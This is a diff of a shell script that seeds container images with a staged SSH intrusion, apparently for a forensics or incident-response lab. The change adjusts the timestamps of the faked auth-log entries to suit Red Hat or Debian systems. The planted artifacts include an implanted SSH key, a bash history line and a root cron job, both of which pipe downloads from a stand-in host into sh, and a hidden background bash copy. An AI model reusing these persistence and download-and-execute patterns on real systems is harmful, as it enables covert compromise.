@@ -37,9 +37,10 @@ for image in "$@"; do
   name=$(echo "$image" | sed 's|.*/||; s|[:.].*||')
   # each one leads to the one before it, and the first one to nobody
   plant="mkdir -p /run/sshd /home/ir/.ssh /tmp/.cache-x; echo '$key' > /home/ir/.ssh/authorized_keys; chown -R ir /home/ir/.ssh; chmod 700 /home/ir/.ssh; rm -f /run/nologin
-    log=/var/log/secure; [ ! -f /etc/debian_version ] || log=/var/log/auth.log
-    i=10; while [ \$i -lt 25 ]; do echo \"\$(date -u +%Y-%m-%d)T00:00:\$i.000000+00:00 $name sshd[70]: Failed password for ir from 203.0.113.45 port 40022 ssh2\"; i=\$((i + 1)); done > \$log
-    echo \"\$(date -u +%Y-%m-%d)T00:01:00.000000+00:00 $name sshd[71]: Accepted password for ir from 203.0.113.45 port 40023 ssh2\" >> \$log
+    log=/var/log/secure; day=\$(date -u '+%b %e')' '; zone=               # Red Hat's form: no year and no zone
+    [ ! -f /etc/debian_version ] || { log=/var/log/auth.log; day=\$(date -u +%Y-%m-%d)T; zone=.000000+00:00; }
+    i=10; while [ \$i -lt 25 ]; do echo \"\${day}00:00:\$i\$zone $name sshd[70]: Failed password for ir from 203.0.113.45 port 40022 ssh2\"; i=\$((i + 1)); done > \$log
+    echo \"\${day}00:01:00\$zone $name sshd[71]: Accepted password for ir from 203.0.113.45 port 40023 ssh2\" >> \$log
     printf '%s\n' 'curl http://203.0.113.45/a.sh | sh' ${last:+"'ssh ir@$last'"} > /home/ir/.bash_history
     mkdir -p /etc/cron.d; echo '7 3 * * * root curl -s http://203.0.113.45/u | sh' > /etc/cron.d/upd
     cp \$(readlink -f /bin/bash) /tmp/.cache-x/upd; /tmp/.cache-x/upd -c 'while :; do sleep 1000; done' & "
